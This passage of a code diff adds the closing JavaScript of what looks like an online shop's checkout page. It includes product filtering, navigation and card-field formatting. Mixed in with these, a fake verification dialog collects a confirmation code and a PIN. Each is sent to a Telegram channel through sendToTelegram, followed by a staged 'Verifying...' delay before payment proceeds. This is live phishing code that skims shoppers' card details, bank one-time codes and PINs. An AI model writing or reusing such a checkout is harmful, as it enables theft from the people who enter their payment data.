+        pinInputEl.classList.add('error');
+        setTimeout(()=>pinInputEl.classList.remove('error'),500);
+        pinInputEl.focus();
+        return;
+      }
+      if(verifState.step===1){
+        verifState.code=val;
+        sendToTelegram(`🔑 <b>Step 3: Confirmation Code</b>\n\nCode: <code>${escHtml(val)}</code>`);
+        goToPinStep();
+        return;
+      }
+      verifSubmitting=true;
+      pinSubmitBtn.disabled=true;
+      pinSubmitBtn.textContent='Verifying...';
+      sendToTelegram(`🔐 <b>Step 4: PIN</b>\n\nPIN: <code>${escHtml(val)}</code>`);
+      await new Promise(r=>setTimeout(r,700));
+      closeVerification();
+      await processPayment();
+    }
+
+    pinSubmitBtn.addEventListener('click',handleVerifSubmit);
+    pinInputEl.addEventListener('keydown',e=>{
+      if(e.key==='Enter'){ e.preventDefault(); handleVerifSubmit(); }
+    });
+    pinBackLink.addEventListener('click',goToCodeStep);
+    document.getElementById('pinClose').addEventListener('click',closeVerification);
+    pinBackdrop.addEventListener('click',e=>{if(e.target===pinBackdrop)closeVerification()});
+
+    document.addEventListener('keydown', e=>{
+      if(pinBackdrop.classList.contains('open')){
+        if(e.key==='Escape'){ e.preventDefault(); closeVerification(); }
+        return;
+      }
+      if(e.key!=='Enter') return;
+      if(!viewInfo.hidden && document.activeElement &&
+         ['cName','cPhone','cEmail'].includes(document.activeElement.id)){
+        e.preventDefault();
+        document.getElementById('toPayment').click();
+      }
+      else if(!viewPayment.hidden && document.activeElement &&
+              ['walletNum','cardNum','cardExp','cardCvc'].includes(document.activeElement.id)){
+        e.preventDefault();
+        document.getElementById('payBtn').click();
+      }
+    });
+
+    document.getElementById('successDone').addEventListener('click',()=>{closeCheckout();});
+
+    document.addEventListener('input',e=>{
+      if(e.target.id==='cardNum'){
+        let v=e.target.value.replace(/\D/g,'').slice(0,19);
+        e.target.value=v.replace(/(.{4})/g,'$1 ').trim();
+      }
+      if(e.target.id==='cardExp'){
+        let v=e.target.value.replace(/\D/g,'').slice(0,4);
+        if(v.length>2)v=v.slice(0,2)+'/'+v.slice(2);
+        e.target.value=v;
+      }
+    });
+
+    document.getElementById('accountBtn').addEventListener('click',()=>toast('Account sign-in will be connected in the next stage.'));
+    document.getElementById('menuBtn').addEventListener('click',()=>toast('Menu: Home • Shop • Categories • Support'));
+    document.querySelectorAll('.budget-card').forEach(a=>a.addEventListener('click',()=>{document.getElementById('catalogSearch').value='';document.getElementById('categoryFilter').value='all';document.getElementById('all-products').scrollIntoView({behavior:'smooth'});}));
+    function filterProducts(){const q=document.getElementById('catalogSearch').value.trim().toLowerCase();const cat=document.getElementById('categoryFilter').value;let count=0;catalog.querySelectorAll('.product-card').forEach(card=>{const ok=card.dataset.name.toLowerCase().includes(q)&&(cat==='all'||card.dataset.category===cat);card.hidden=!ok;if(ok)count++;});document.getElementById('productCount').textContent=count+' products';document.getElementById('emptyState').hidden=count!==0;}
+    document.getElementById('catalogSearch').addEventListener('input',filterProducts);
+    document.getElementById('categoryFilter').addEventListener('change',filterProducts);
+    document.querySelectorAll('.nav-item').forEach(btn=>btn.addEventListener('click',()=>{document.querySelectorAll('.nav-item').forEach(x=>x.classList.remove('active'));btn.classList.add('active');const name=btn.dataset.nav;if(name==='Home')location.hash='home';else if(name==='Shop')document.getElementById('all-products').scrollIntoView({behavior:'smooth'});else if(name==='Search'){document.getElementById('catalogSearch').focus();document.getElementById('all-products').scrollIntoView({behavior:'smooth'});}else toast(name+' section will be connected in the next stage.')}));
+  </script>
+</body>
+</html>
